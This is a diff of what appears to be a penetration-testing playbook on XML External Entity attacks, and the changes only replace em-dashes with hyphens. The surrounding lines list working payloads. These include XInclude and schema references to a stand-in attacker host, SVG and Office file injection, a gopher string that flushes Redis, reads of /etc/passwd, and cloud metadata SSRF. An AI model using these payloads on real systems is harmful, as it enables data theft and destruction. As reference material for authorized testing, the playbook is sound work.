@@ -7,7 +7,7 @@ tags: [vuln_assess, exploitation]
 # XXE (XML External Entity)
 
 ## When this fires
-The server parses attacker-influenced XML: XML/SOAP APIs, SAML, RSS import, or office/SVG file uploads (DOCX/XLSX are zipped XML — inject into `word/document.xml` etc.).
+The server parses attacker-influenced XML: XML/SOAP APIs, SAML, RSS import, or office/SVG file uploads (DOCX/XLSX are zipped XML - inject into `word/document.xml` etc.).
 
 ## Detect
 ```xml
@@ -56,14 +56,14 @@ If `/etc/passwd` comes back in the response → classic in-band XXE. No reflecti
 - **Parameter entities (blind XXE)**: Even if general entities blocked, parameter entities (`<!ENTITY % p SYSTEM "..."> %p;`) may still work for OOB.
 - **`expect` / `php://` / `data:` / `jar:` wrappers**: If entity expansion works, try protocol handlers for SSRF/RCE.
 - **XML Schema (XSD) `xsi:schemaLocation`**: `xsi:schemaLocation="ns http://attacker/evil.xsd"` → parser fetches XSD → SSRF.
-- **XInclude**: `<xi:include href="http://attacker/evil.xml" parse="xml"/>` — if XInclude enabled.
+- **XInclude**: `<xi:include href="http://attacker/evil.xml" parse="xml"/>` - if XInclude enabled.
 - **SVG / Office XML**: `.svg` (XML-based) → `<image xlink:href="http://attacker/...">` or `<use xlink:href="...">`. `.docx`/`.xlsx` → unzip, inject into `word/document.xml` or `xl/workbook.xml`, re-zip.
-- **SAML / WS-Federation**: `SAMLResponse` / `wst:RequestSecurityToken` — signed XML; if signature validation skipped or cert trusted → XXE in assertion.
+- **SAML / WS-Federation**: `SAMLResponse` / `wst:RequestSecurityToken` - signed XML; if signature validation skipped or cert trusted → XXE in assertion.
 
 ### XXE → SSRF chains (2024)
-- **Cloud metadata via XXE**: `file:///etc/passwd` works, but `http://169.254.169.254/latest/meta-data/` requires `http`/`https` scheme — some parsers block external HTTP but allow `file`. Try `file:///proc/net/tcp` for port scan.
+- **Cloud metadata via XXE**: `file:///etc/passwd` works, but `http://169.254.169.254/latest/meta-data/` requires `http`/`https` scheme - some parsers block external HTTP but allow `file`. Try `file:///proc/net/tcp` for port scan.
 - **gopher:// via XXE**: `gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aflushall%0d%0a` → Redis flush via XXE if parser supports `gopher`.
-- **XXE in SOAP headers**: `wsse:Security` / `wsse:BinarySecurityToken` — if parsed separately.
+- **XXE in SOAP headers**: `wsse:Security` / `wsse:BinarySecurityToken` - if parsed separately.
 
 ### Tooling
 - **`nuclei -tags xxe`** (2024): `xxe-file-read`, `xxe-blind-oob`, `xxe-ssrf`, `xxe-svg`, `xxe-docx`, `xxe-saml`.
